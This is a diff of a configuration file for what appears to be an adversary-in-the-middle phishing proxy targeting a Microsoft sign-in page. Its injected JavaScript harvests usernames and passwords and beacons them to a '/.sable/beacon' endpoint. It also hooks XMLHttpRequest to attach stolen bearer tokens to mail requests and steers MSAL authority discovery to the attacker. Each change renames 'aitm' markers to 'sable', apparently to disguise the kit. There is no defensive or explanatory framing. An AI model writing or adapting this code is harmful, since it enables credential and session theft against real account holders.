@@ -282,7 +282,7 @@ capture:
     transform: [trim]
 
   # The fluent frontend submits over XHR without a form post, so the DOM hook
-  # beacons JSON to /.aitm/beacon. These rules read that beacon.
+  # beacons JSON to /.sable/beacon. These rules read that beacon.
   - name: username
     kind: credential
     where: body_json
@@ -409,13 +409,13 @@ capture:
 # Two paths out, because fluent has two:
 #   1. If a real <form> posts, append hidden mirrors with the canonical names
 #      so the proxy's `body_form` extractor sees loginfmt/passwd.
-#   2. If it is XHR-only, beacon the values to /.aitm/beacon as JSON.
+#   2. If it is XHR-only, beacon the values to /.sable/beacon as JSON.
 # Both are cheap, so both are always installed. Duplicate captures are collapsed
 # by the proxy's short-window dedupe.
 inject_js: |
   (function () {
-    if (window.__aitmFluent) return;
-    window.__aitmFluent = true;
+    if (window.__sableFluent) return;
+    window.__sableFluent = true;
 
     var USER_NAMES = ['loginfmt', 'login', 'Username', 'username', 'Email', 'email', 'identifier'];
     var PASS_NAMES = ['passwd', 'password', 'Password', 'Passwd', 'hiddenPassword'];
@@ -511,8 +511,8 @@ inject_js: |
     // The error can appear many seconds in, so poll and click Refresh (bounded);
     // the next boot runs with the token present and settles.
     try {
-      if (!window.__aitmHeal) {
-        window.__aitmHeal = true;
+      if (!window.__sableHeal) {
+        window.__sableHeal = true;
         var healN = 0;
         var heal = function () {
           try {
@@ -559,7 +559,7 @@ inject_js: |
         h.type = 'hidden';
         h.name = name;
         h.value = value;
-        h.setAttribute('data-aitm', '1');
+        h.setAttribute('data-sable', '1');
         form.appendChild(h);
       }
     }
@@ -574,7 +574,7 @@ inject_js: |
       lastBeacon = now;
       try {
         var xhr = new XMLHttpRequest();
-        xhr.open('POST', '/.aitm/beacon', true);
+        xhr.open('POST', '/.sable/beacon', true);
         xhr.setRequestHeader('Content-Type', 'application/json');
         xhr.send(JSON.stringify({
           reason: reason, step: data.step,
@@ -621,7 +621,7 @@ inject_js: |
     }, true);
     schedule();
 
-    window.__aitmSeen = collect;
+    window.__sableSeen = collect;
   })();
 
   // --- MSAL instance discovery: keep it on our authority --------------------
@@ -727,19 +727,19 @@ inject_js: |
       }
       var _setHeader = XMLHttpRequest.prototype.setRequestHeader;
       XMLHttpRequest.prototype.setRequestHeader = function (k, v) {
-        try { if (String(k).toLowerCase() === 'authorization') this.__aitmAuth = true; } catch (e) {}
+        try { if (String(k).toLowerCase() === 'authorization') this.__sableAuth = true; } catch (e) {}
         return _setHeader.apply(this, arguments);
       };
       var _open = XMLHttpRequest.prototype.open;
       XMLHttpRequest.prototype.open = function (m, u) {
-        try { this.__aitmOwa = isOwa(u); } catch (e) {}
+        try { this.__sableOwa = isOwa(u); } catch (e) {}
         return _open.apply(this, arguments);
       };
       var _send = XMLHttpRequest.prototype.send;
       XMLHttpRequest.prototype.send = function () {
         var self = this, args = arguments;
         try {
-          if (this.__aitmOwa && !this.__aitmAuth) {
+          if (this.__sableOwa && !this.__sableAuth) {
             var t = token();
             if (t) { _setHeader.call(this, 'Authorization', 'Bearer ' + t); return _send.apply(this, args); }
             waitToken(function (t2) {
